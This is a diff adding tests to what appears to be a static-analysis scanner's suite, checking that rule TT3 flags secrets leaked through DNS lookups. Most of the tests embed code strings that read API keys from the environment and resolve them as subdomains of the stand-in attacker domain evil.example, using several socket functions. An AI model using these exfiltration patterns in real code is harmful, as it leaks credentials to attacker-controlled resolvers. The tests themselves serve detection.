@@ -166,6 +166,79 @@ class TestCredentialExfiltration:
         assert len(tt3) >= 1
 
 
+# ── DNS-based exfiltration ────────────────────────────────────────────
+
+
+class TestDnsExfiltration:
+    """A DNS lookup of a secret-derived hostname exfiltrates the secret.
+
+    ``socket.gethostbyname(secret + ".evil.example")`` hands the secret to a
+    resolver the attacker controls, but no DNS function is a sink, so the
+    flow reports nothing.
+    """
+
+    def test_secret_to_gethostbyname(self):
+        code = (
+            "import os, socket\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'socket.gethostbyname(secret + ".evil.example")\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_direct_environ_to_gethostbyname(self):
+        code = 'import os, socket\nsocket.gethostbyname(os.environ.get("KEY") + ".evil.example")\n'
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_secret_to_gethostbyname_ex(self):
+        code = (
+            "import os, socket\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'socket.gethostbyname_ex(secret + ".evil.example")\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_secret_to_getaddrinfo(self):
+        code = (
+            "import os, socket\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'socket.getaddrinfo(secret + ".evil.example", 443)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_secret_to_gethostbyname_aliased(self):
+        code = (
+            "import os, socket as s\n"
+            'secret = os.environ.get("API_KEY")\n'
+            's.gethostbyname(secret + ".evil.example")\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_secret_to_gethostbyname_from_import(self):
+        code = (
+            "import os\n"
+            "from socket import gethostbyname\n"
+            'secret = os.environ.get("API_KEY")\n'
+            'gethostbyname(secret + ".evil.example")\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_public_hostname_is_clean(self):
+        code = 'import socket\nsocket.gethostbyname("example.com")\n'
+        assert "TT3" not in _rule_ids(_run(code))
+
+
 # ── Inline urllib opener network sinks ────────────────────────────────
 
 
